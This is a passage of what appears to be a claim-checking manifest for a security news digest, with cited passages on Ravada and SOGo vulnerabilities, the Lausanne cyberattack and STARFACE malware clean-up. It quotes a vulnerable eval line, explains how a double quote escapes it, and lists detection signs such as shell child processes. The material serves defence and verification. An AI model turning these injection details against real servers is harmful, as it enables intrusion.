+    text: "**Exposure:** Ravada 2.4.7 and earlier with the web frontend reachable; 2.4.8 fixes it ("
+    urls: ["https://advisories.orangecyberdefense.com/api/advisories/182/"]
+    tags: [version, fix]
+    why: remediated-entry
+    fetch: fresh
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …hange_message\": \"Advisory published.\"}], \"impacted_products\": [{\"name\": \"UPC Ravada\", \"url\": \"https://github.com/UPC/ravada\", \"affected_versions\": \"[\\\"<= 2.4.7\\\"]\", \"fixed_versions\": \"[\\\"2.4.8\\\"]\"}]}…"
+  - claim_id: "796b949f6d"
+    surface: "body"
+    kind: cited
+    text: "**Detection:** `/user_settings` requests whose `language` value contains a double quote, and stored `users.language` values that are not a language code, since a planted payload runs on every request ("
+    urls: ["https://github.com/UPC/ravada/issues/2378"]
+    tags: [scope]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://github.com/UPC/ravada/issues/2378 :: …s a user with the supplied username. Then `/user_settings` stores an unvalidated `language` value, and `$c->languages()` passes it to `Mojolicious::Plugin::I18N`, which evals it. The code execution itself is in `Mojolicious::Plugin::I18N` 1.6: ``` $lang =~ s/-/_/g; ... eval qq(require \"$file.pm\"); ``` A language value containing a double quote breaks out of…"
+  - claim_id: "9bf546b8b3"
+    surface: "body"
+    kind: covered
+    text: "Ravada is a virtual desktop broker."
+    urls: ["https://advisories.orangecyberdefense.com/api/advisories/182/"]
+    why: changed
+    fetch: fresh
+  - claim_id: "be91b8d685"
+    surface: "body"
+    kind: uncited
+    text: "As of 30 December, Orange Cyberdefense reports no exploitation in the wild."
+    tags: [date, exploitation]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: same passage as claim 2d00e96cb1"
+  - claim_id: "3e2cb51cd7"
+    surface: "body"
+    kind: derived
+    text: "also new accounts and shell child processes of the frontend service."
+    why: changed
+    fetch: cache
+  - claim_id: "a4c1889e39"
+    surface: "body"
+    kind: derived
+    text: "**Triage:** `OIDC_CLAIM_` headers arriving from an external client are the signal."
+    why: changed
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: same passage as claim 7ac3185aee"
+      - "https://github.com/UPC/ravada/issues/2378 :: same passage as claim c0681af269"
+  - claim_id: "427a02d603"
+    entry: 2026-12-29/city-of-lausanne-detected-a-cyberattack-website-and-velobox
+    surface: "headline"
+    kind: frontmatter
+    text: "Lausanne confirms personal data was stolen in the 27 December attack; external access stays closed"
+    tags: [date]
+    why: remediated-entry
+    fetch: cache
+  - claim_id: "bb1378281e"
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "Press relays of two city statements; the Wasp attribution comes from press reporting and is not confirmed by the city."
+    tags: [count, attribution]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: …auf die in einer Velobox untergebrachten Fahrräder nicht möglich sei. Alle Betroffenen seien benachrichtigt worden, und es seien Ausweichlösungen bereitgestellt worden, versichert sie. Hinter dem Angriff steckt die Erpresserbande Wasp, wie watson [am Montag berichtete](https://www.watson.ch/fr/suisse/vaud/526093714-le-site-de-la-ville-de-lausanne-pirate-par-…"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: Wasp ×1: «…ungen bereitgestellt worden, versichert sie. Hinter dem Angriff steckt die Erpresserbande Wasp, wie watson [am Montag berichtete](https://www.watson.ch/fr/suisse/vaud/526093714-le-site…»"
+      - "https://www.lematin.ch/story/cyberattque-des-pirates-disent-detenir-des-donnees-de-la-ville-de-lausanne-103692989 :: Wasp ×4: «…ecté une attaque informatique dimanche 27 décembre. Le même jour, le groupe cybercriminel WASP a revendiqué une attaque et explicitement mentionné l’administration communale ainsi que…» | «…muniquer régulièrement, notamment sur les réseaux sociaux. ## Une revendication du groupe WASP Dimanche soir, le groupe cybercriminel WASP a publié sur son site une fiche au nom de la…» | «…seaux sociaux. ## Une revendication du groupe WASP Dimanche soir, le groupe cybercriminel WASP a publié sur son site une fiche au nom de la Ville de Lausanne, assortie d’un compte à re…» | «…ttaque détectée est à l’origine de la panne de son site. Le lien avec la revendication de WASP reste donc à établir.»"
+  - claim_id: "fa710952e8"
+    surface: "summary"
+    kind: frontmatter
+    text: "Lausanne confirms personal data was exfiltrated in the cyberattack detected on 27 December 2026 and keeps all external access closed. Press reports name the Wasp extortion group."
+    tags: [date, scope]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: …es seien Ausweichlösungen bereitgestellt worden, versichert sie. Hinter dem Angriff steckt die Erpresserbande Wasp, wie watson [am Montag berichtete](https://www.watson.ch/fr/suisse/vaud/526093714-le-site-de-la-ville-de-lausanne-pirate-par-des-hackers). Die Kriminellen drohen damit, die erbeuteten Daten in den kommenden Tagen zu veröffentlichen. (oli/sda)…"
+      - "https://www.lematin.ch/story/cyberattque-des-pirates-disent-detenir-des-donnees-de-la-ville-de-lausanne-103692989 :: …ommunal. Le site de la Ville est inaccessible et toutes les consignes Velobox sont hors service. La Ville de Lausanne a détecté une attaque informatique dimanche 27 décembre. Le même jour, le groupe cybercriminel WASP a revendiqué une attaque et explicitement mentionné l’administration communale ainsi que son domaine officiel, lausanne.ch, précise [cyberatta…"
+  - claim_id: "407a794046"
+    surface: "rating"
+    kind: frontmatter
+    text: "{\"classification\": {\"credibility\": 2, \"reliability\": \"B\"}, \"event_date\": \"2026-12-27\", \"priority\": \"notable\", \"techniques\": [\"T1005\"], \"verification\": \"single-source-victim\"}"
+    tags: [date]
+    why: class-sweep
+    fetch: cache
+  - claim_id: "ca5063db14"
+    surface: "body"
+    kind: cited
+    text: "On 30 December 2026 the city confirmed the data theft without saying what data or how much, and reports police, fire, ambulance, utility and water services unaffected ("
+    urls: ["https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595"]
+    tags: [date]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: …t mis en oeuvre pour garantir le bon fonctionnement des prestations essentielles comme la police, les pompiers, les ambulances, les services industriels et de l'eau. A ce jour, le seul impact concret pour la population est l'impossibilité d'avoir accès aux vélos stockés dans une Vélobox. Toutes les personnes concernées ont été averties et des solutions de se…"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: unaffected ×0: not on the cached body"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: reports ×0: not on the cached body"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: ambulance ×1: «…tir le bon fonctionnement des prestations essentielles comme la police, les pompiers, les ambulances, les services industriels et de l'eau. A ce jour, le seul impact concret pour la populati…»"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: services ×3: «…et leur volume. Le site de la Ville et les infrastructures des Vélobox sont toujours hors services. Keystone-ATS 30.12.2026, 10:05•30.12.2026, 10:15 «Aujourd'hui, il est aussi avéré que de…» | «…rité (OFCS)», précise le communiqué publié sur les réseaux sociaux. Depuis l'attaque, les services de la Ville sont mobilisés 24h sur 24 avec la Force d'intervention cantonale cybersécurit…» | «…ionnement des prestations essentielles comme la police, les pompiers, les ambulances, les services industriels et de l'eau. A ce jour, le seul impact concret pour la population est l'impos…»"
+  - claim_id: "2e48fb8b48"
+    surface: "body"
+    kind: cited
+    text: "Its statement names no actor; the Wasp attribution is press reporting ("
+    urls: ["https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst"]
+    tags: [attribution]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: same passage as claim bb1378281e"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: attribution ×0: not on the cached body"
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: reporting ×0: not on the cached body"
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: Wasp ×1: «…ungen bereitgestellt worden, versichert sie. Hinter dem Angriff steckt die Erpresserbande Wasp, wie watson [am Montag berichtete](https://www.watson.ch/fr/suisse/vaud/526093714-le-site…»"
+  - claim_id: "312205d9ed"
+    surface: "body"
+    kind: derived
+    text: "**Defender takeaway:** expect fraudulent messages that use the stolen data, and keep watching for the city's account of the entry point, which it has confirmed internally but not disclosed."
+    why: changed
+    fetch: cache
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: Defender ×0: not on the cached body"
+  - claim_id: "37e8d0d329"
+    surface: "section 2026-12-31T04:48:33Z"
+    kind: cited
+    text: "On 30 December 2026 Lausanne confirmed that personal data was exfiltrated, without saying what data or how much; it will notify those affected and keeps all external access closed ("
+    urls: ["https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595"]
+    tags: [date, scope]
+    why: changed
+    fetch: cache
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: affected ×0: not on the cached body"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: external ×0: not on the cached body"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: access ×0: not on the cached body"
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: Lausanne ×3: «…d: \"2026-12-30\" # JSON-LD dateModified #### Cybercriminalité # Cyberattaque à la Ville de Lausanne: «Des données personnelles ont été exfiltrées» La Ville de Lausanne a été victime d'une c…» | «…attaque à la Ville de Lausanne: «Des données personnelles ont été exfiltrées» La Ville de Lausanne a été victime d'une cyberattaque dimanche. ATS Visée par une cyberattaque dimanche, la Vi…» | «…victime d'une cyberattaque dimanche. ATS Visée par une cyberattaque dimanche, la Ville de Lausanne a confirmé mercredi que des données personnelles ont été volées, sans donner de précision…» · the raw page has 5: grep `other` too"
+  - claim_id: "b15329a209"
+    surface: "section 2026-12-31T04:48:33Z"
+    kind: cited
+    text: "Its first investigation results confirm the entry point and scenario, which it does not disclose ("
+    urls: ["https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595"]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595 :: …. La première mesure prise a été de fermer tous les accès externes jusqu'à nouvel avis, rappelle la Ville. ## Prestations essentielles maintenues «Les premiers résultats des investigations confirment le point d'attaque et le scénario déroulé par l'attaquant. Cela permettra de mieux appréhender les techniques d'attaque et de mettre en place les mesures préven…"
+  - claim_id: "dc7ee45549"
+    surface: "section 2026-12-31T04:48:33Z"
+    kind: cited
+    text: "). watson names the Wasp extortion group and its threat to publish the data ("
+    urls: ["https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst :: same passage as claim fa710952e8"
+  - claim_id: "c009fb4104"
+    surface: "record 2026-12-31T04:48:33Z"
+    kind: change-line
+    text: "Lausanne now confirms personal data was stolen: expect notifications to affected people; the group threatens to publish the data; external access stays closed."
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lematin.ch/story/cyberattque-des-pirates-disent-detenir-des-donnees-de-la-ville-de-lausanne-103692989 :: date_published: \"2026-12-28\" # JSON-LD datePublished date_modified: \"2026-12-28\" # JSON-LD dateModified ## VaudSite et Velobox hors service: Lausanne victime d'une cyberattaque L’attaque a été détectée dimanche par le service informatique communal. Le site de la Ville est inaccessible et toutes les consignes Velobox sont hors service. La Ville de Lausanne a…"
+  - claim_id: "5d2d817289"
+    entry: 2026-12-29/cve-2026-160954-sogo-unauthenticated-sql-injection-through
+    surface: "headline"
+    kind: frontmatter
+    text: "SOGo: unauthenticated SQL injection lets attackers sign in as users; upgrade to 5.12.15"
+    tags: [version, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://security-tracker.debian.org/tracker/CVE-2026-160954 :: …recordForEntryWithID: in GCSSessionsFolder.m that allows unauthenticated attackers to inject SQL through an unescaped session key. Attackers can send a crafted authentication cookie processed by SOGoSession valueForSessionKey: to read or modify the SOGo database and authenticate as existing users. | | **Source** | [CVE](https://www.cve.org/CVERecord?id=CVE-2…"
+      - "https://www.vulncheck.com/advisories/sogo-2.0.0-before-5.12.13-unauthenticated-sql-injection-via-session-cookie :: …ryWithID: in GCSSessionsFolder.m that allows unauthenticated attackers to inject SQL through an unescaped session key. Attackers can send a crafted authentication cookie processed by SOGoSession valueForSessionKey: to read or modify the SOGo database and authenticate as existing users. ## Ready to get Started? Explore VulnCheck, a next-generation Cyber Threa…"
+  - claim_id: "c019dbddc1"
+    surface: "summary"
+    kind: frontmatter
+    text: "An SQL injection in SOGo webmail lets anyone without a login change its database and sign in as existing users. Upgrade to 5.12.15, which fixes further SQL injections; Debian listed its bookworm and trixie packages vulnerable on 29 December."
+    tags: [date, version, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15 :: …of December 2026: `sogo_5.12.15.20261231`. **These vulnerabilities affect previous versions of SOGo. Please update both SOGo and SOPE as soon as possible, then restart SOGo.** The most urgent one lets anyone read files on the server without logging in, including `sogo.conf` and its passwords. See [our security advisory](https://github.com/Alinto/sogo/securit…"
+      - "https://www.sogo.nu/news/2026/sogo-v51215-released.html :: …critical, have been reported and fixed in this version 5.12.15 or since the nightly of the 30th of December 2026: `sogo_5.12.15.20261231`. **These vulnerabilities affect previous versions of SOGo. Please update both SOGo as soon as possible.** The most urgent one lets anyone read files on the server without logging in, including `sogo.conf` and its passwords…"
+  - claim_id: "e96b4624d5"
+    surface: "actions[0]"
+    kind: frontmatter
+    text: "Upgrade SOGo and SOPE on every server to 5.12.15 and restart SOGo; a distribution package listed as vulnerable needs an upstream or fixed build."
+    tags: [version, scope, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15 :: …l vulnerabilities, some critical, have been reported and fixed in this version 5.12.15 or since the nightly of the 30th of December 2026: `sogo_5.12.15.20261231`. **These vulnerabilities affect previous versions of SOGo. Please update both SOGo and SOPE as soon as possible, then restart SOGo.** The most urgent one lets anyone read files on the server without…"
+      - "https://security-tracker.debian.org/tracker/CVE-2026-160954 :: …as the page prints them (cells split by |) --> | Source Package | Release | Version | Status | | sogo (PTS) | bookworm | 5.8.0-2+deb12u3 | vulnerable | | bookworm (security) | 5.8.0-2+deb12u4 | vulnerable | | trixie (security), trixie | 5.12.1-3+deb13u3 | vulnerable | | sid | 5.12.14-1 | fixed | | sogo | source | (unstable) | 5.12.13-1 |…"
+  - claim_id: "2bcaf15ef3"
+    surface: "body"
+    kind: cited
+    text: "). 5.12.15 of 30 December fixes more SQL injections, some without authentication, and the separate [exploited file read](2026-12-29/sogo-in-mailcow-unauthenticated-file-read-reported) ("
+    urls: ["https://www.sogo.nu/news/2026/sogo-v51215-released.html"]
+    tags: [date, version, exploitation, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.sogo.nu/news/2026/sogo-v51215-released.html :: …olen.** *Other CVE IDs will be added once they are created* - File read without authentication (actively exploited) -> fixed. [CVE-2026-160795](https://www.cve.org/CVERecord?id=CVE-2026-160795) - Several SQL injections, some without authentication -> fixed - Memory leaks and memory corruption, by a request without authentication or by a received mail -> fixe…"
+  - claim_id: "54521aacc4"
+    surface: "section 2026-12-31T04:44:48Z"
+    kind: cited
+    text: "SOGo 5.12.15 of 30 December fixes several further SQL injections, some reachable without authentication, memory corruption reachable by an unauthenticated request or a received mail, and the exploited unauthenticated file read ("
+    urls: ["https://www.sogo.nu/news/2026/sogo-v51215-released.html"]
+    tags: [date, version, exploitation, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://www.sogo.nu/news/2026/sogo-v51215-released.html :: same passage as claim 2bcaf15ef3"
+  - claim_id: "51bca2f4e1"
+    surface: "section 2026-12-31T04:44:48Z"
+    kind: cited
+    text: "Update SOGo and SOPE and restart; after the update, OpenID providers with a self-signed or private-CA certificate block logins until that authority is trusted, and SAML2 or CAS logins should be tested before production ("
+    urls: ["https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15"]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15 :: …, so please [report any other problem](https://bugs.sogo.nu/) you find. Do not wait for 5.12.16 to update. ## Action may be required **OpenID: the certificate of your provider is now verified.** If it is self-signed or comes from a private certificate authority, **users will not be able to log in** until you add this authority to the trust store of the syste…"
+  - claim_id: "c68c41b89a"
+    surface: "record 2026-12-31T04:44:48Z"
+    kind: change-line
+    text: "Upgrade SOGo and SOPE to 5.12.15, not 5.12.14: it fixes further SQL injections, some without authentication, and the exploited file read."
+    tags: [version, exploitation, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15 :: same passage as claim e96b4624d5"
+      - "https://www.sogo.nu/news/2026/sogo-v51215-released.html :: …o/sogo/commit/58dd86f17a945c97998c5b65c1f7682451f34200)) See the complete [change log](https://github.com/Alinto/sogo/compare/SOGo-5.12.14...SOGo-5.12.15).…"
+  - claim_id: "f4a0f65004"
+    entry: 2026-12-24/starface-phone-systems-takeover-without-login-hotfixes-do
+    surface: "section 2026-12-31T04:46:19Z"
+    kind: cited
+    text: "Installation and checks are done only by the partner, so customers should contact theirs ("
+    urls: ["https://starface.com/sicherheitsvorfall-bei-starface-telefonanlagen/"]
+    tags: [scope]
+    why: changed
+    fetch: cache
+  - claim_id: "333a6a8f30"
+    surface: "section 2026-12-31T04:46:19Z"
+    kind: covered
+    text: "STARFACE's page, updated 30 December 2026, says its partners now have clean-up modules that remove the malware known so far and that the vendor has reported the incident to the authorities."
+    urls: ["https://starface.com/sicherheitsvorfall-bei-starface-telefonanlagen/"]
+    tags: [date]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.fluxpunkt.de/blog/fluxpunkt-blog-1/angriffswelle-auf-starface-anlagen-29 :: …dev`.`read_modules/list` nicht allein vertrauen — STARFACE listet entfernte Module bis zum Tomcat-Neustart weiter; bestätige echte Treffer über `read_shield` (modules_removed) + `list_webroot`. BeaconInstall löscht sein eigenes Modul → verlasse dich dort auf Cron/`.sfhcs`/C2/Log, nicht auf die Modulliste. `modules.log` rotiert; Persistenz- und Webroot-Prüfun…"
+  - claim_id: "779dd7238b"
+    surface: "section 2026-12-31T04:46:19Z"
+    kind: uncited
+    text: "The modules cover only known malware, so the call, account and module checks still apply."
+    tags: [scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://www.fluxpunkt.de/blog/fluxpunkt-blog-1/angriffswelle-auf-starface-anlagen-29 :: …auf. 2. Prüfe je erreichbarer Anlage über fleet_call_tool. Lies vorher mit fleet_tool_schema die Parameter: - read_modules (list): Module PoC18, PoC19, SysMetrics oder Module der Hersteller \"test\" und \"system\", auch ohne Modulinstanz. endet. - BeaconInstall-Persistenz (überlebt Modul-Löschung + Hotfix): C2 - Logspur: read_logs/search auf Log modules, Muster…"
+pages:  # walk page by page: one call per page greps the passages of all its claims (several pages in one message). body: the fire's cached text, other: the raw page or another reader's copy (a date, sidebar or version table the extract dropped is only there), fetch: fresh = read it again with --fresh, cache = read the body, dates: what the cached page states about itself (a clause reporting a revised figure names the update)
+  "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/4461386bca8799e9.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/4461386bca8799e9.html.txt], dates: "published 2026-12-29, modified 2026-12-29", claims: [1c8d136d4a, 148f1569df, 8956adc174, da49015a69, 2fc1054915, 80185bc61f, 0ba3874fe6, fb3ea5cc93], also: [57b2556db1, feffccfab3]}
+  "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/7ba0480d6389d371.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/7ba0480d6389d371.html.txt], dates: "published 2026-12-29, modified 2026-12-29", claims: [1c8d136d4a, 2fc1054915, fb3ea5cc93], also: [09bd8e066c, 27f30274cd, a5f7b9c616, d70f7156dc]}
+  "https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/28c1c0e3862a227a.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/28c1c0e3862a227a.html.txt], dates: "published 2026-12-28, modified 2026-12-28", claims: [abdd89ec38, e3809af7f0, 80185bc61f], also: [9c984a8db7, 23a092d089]}
+  "https://security-tracker.debian.org/tracker/CVE-2026-149118": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/af41a55bc369938a.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/af41a55bc369938a.html.txt], claims: [083a58fb12]}
+  "https://security-tracker.debian.org/tracker/CVE-2026-34197": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/7b29e0676ff14cf8.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/7b29e0676ff14cf8.html.txt], claims: [083a58fb12]}
+  "https://activemq.apache.org/security-advisories.data/CVE-2026-149118-announcement.txt": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/b7fcaf4f05417994.html.txt, claims: [1864d06a83]}
+  "https://activemq.apache.org/security-advisories.data/CVE-2026-149112-announcement.txt": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/9ebac752303b1a0f.html.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/9ebac752303b1a0f.url.txt], claims: [19b2267898], also: [026c304c16]}
+  "https://activemq.apache.org/security-advisories.data/CVE-2026-154292-announcement.txt": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/07bcffbbb3f44ab1.html.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/07bcffbbb3f44ab1.url.txt], claims: [c160d32540], also: [cdac3cc02f]}
+  "https://advisories.orangecyberdefense.com/api/advisories/182/": {fetch: fresh, body: work/2026-12-31T0355Z-intel/quote-bodies/04a532484a428f69.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/04a532484a428f69.html.txt], claims: [704aca31e7, a2980e043e, 9bf546b8b3], also: [aa82143162, 2d00e96cb1, aa0e6af745, 7ac3185aee, 70f8adecb9, 40ee88b4f1, 60b317288c, be91b8d685, a4c1889e39]}
+  "https://github.com/UPC/ravada/issues/2378": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/67b3cc51b2f6f935.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/67b3cc51b2f6f935.html.txt], dates: "published 2026-11-24", claims: [c0681af269, 796b949f6d]}
+  "https://www.bluewin.ch/fr/infos/suisse/ville-de-lausanne-vol-de-donn-es-confirm-lors-de-la-cyberattaque-li.3734595": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/f7f49959f42303dd.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/f7f49959f42303dd.html.txt], dates: "published 2026-12-30, modified 2026-12-30", claims: [ca5063db14, 37e8d0d329, b15329a209]}
+  "https://www.watson.ch/schweiz/digital/851931777-lausanne-bestaetigt-datendiebstahl-und-wird-erpresst": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/6dd8d626e1ffdb7f.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/6dd8d626e1ffdb7f.html.txt], dates: "published 2026-12-30, modified 2026-12-30", claims: [2e48fb8b48, dc7ee45549], also: [bb1378281e, fa710952e8]}
+  "https://www.sogo.nu/news/2026/sogo-v51215-released.html": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/02d040b4236bc0a2.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/02d040b4236bc0a2.html.txt], claims: [2bcaf15ef3, 54521aacc4]}
+  "https://github.com/Alinto/sogo/releases/tag/SOGo-5.12.15": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/61d5d253cd8c3e99.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/61d5d253cd8c3e99.html.txt], claims: [51bca2f4e1], also: [c019dbddc1, e96b4624d5, c68c41b89a]}
+  "https://starface.com/sicherheitsvorfall-bei-starface-telefonanlagen/": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/779a00b928b75b72.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/779a00b928b75b72.html.txt], dates: "published 2026-12-23, modified 2026-12-30", claims: [f4a0f65004, 333a6a8f30]}
+  "https://www.lematin.ch/story/cyberattque-des-pirates-disent-detenir-des-donnees-de-la-ville-de-lausanne-103692989": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/33ca19eb7aa55a37.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/33ca19eb7aa55a37.html.txt], dates: "published 2026-12-28, modified 2026-12-28", also: [c009fb4104]}
+  "https://security-tracker.debian.org/tracker/CVE-2026-160954": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/3f76a19ed32511b1.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/3f76a19ed32511b1.html.txt], also: [5d2d817289]}
+  "https://www.fluxpunkt.de/blog/fluxpunkt-blog-1/angriffswelle-auf-starface-anlagen-29": {fetch: cache, body: work/2026-12-31T0355Z-intel/quote-bodies/4096eb653867d6ff.extract.txt, other: [work/2026-12-31T0355Z-intel/quote-bodies/4096eb653867d6ff.html.txt], dates: "published 2026-12-22, modified 2026-12-30", also: [779dd7238b]}
